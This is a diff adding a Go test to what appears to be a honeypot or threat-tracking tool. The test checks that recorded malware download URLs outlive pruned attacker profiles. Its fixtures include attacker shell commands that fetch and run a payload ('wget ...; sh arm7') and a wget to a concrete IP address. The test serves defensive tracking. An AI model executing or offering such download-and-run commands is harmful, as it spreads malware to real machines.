@@ -193,6 +193,26 @@ func TestOldLogsKeepTheirDate(t *testing.T) {
 	}
 }
 
+// Profiles are forgotten, a few hundred at a time: what their addresses did is not.
+func TestAddressesOutliveTheirAttackers(t *testing.T) {
+	b := urlBrain(t, "9.9.9.9", "wget "+downURL)
+	now := time.Now().UTC().Format(time.RFC3339)
+	b.mu.Lock()
+	b.seeURLs("adb", "9.9.9.8", "wget "+downURL)
+	b.S.URLInfo[downURL] = &urlNote{Seen: now, IPs: b.S.URLInfo[downURL].IPs} // as an older version left it
+	delete(b.S.Profiles, "9.9.9.9")
+	delete(b.S.Profiles, "9.9.9.8")
+	for _, ip := range []string{"9.9.9.9", "9.9.9.7"} {
+		b.keepURLs(time.Now(), "ssh", ip, "wget "+downURL+"; sh arm7", urlsUnder("wget "+downURL+"; sh arm7"))
+	}
+	b.keepURLs(time.Now(), "ssh", "9.9.9.9", "wget http://94.102.61.22/new", urlsUnder("wget http://94.102.61.22/new"))
+	left := len(b.S.Profiles)
+	b.mu.Unlock()
+	if v := downRow(t, b, downURL); v.State != "wait" || v.Attackers != 3 || v.Cmd == "" || !v.Run || left != 0 || len(b.S.URLInfo) != 1 {
+		t.Errorf("%+v, %d profiles, %d addresses", v, left, len(b.S.URLInfo))
+	}
+}
+
 func TestOfflineAfterTheReport(t *testing.T) {
 	list, _, _ := listURLhaus(t)
 	b := urlBrain(t, "9.9.9.9", "wget "+downURL)
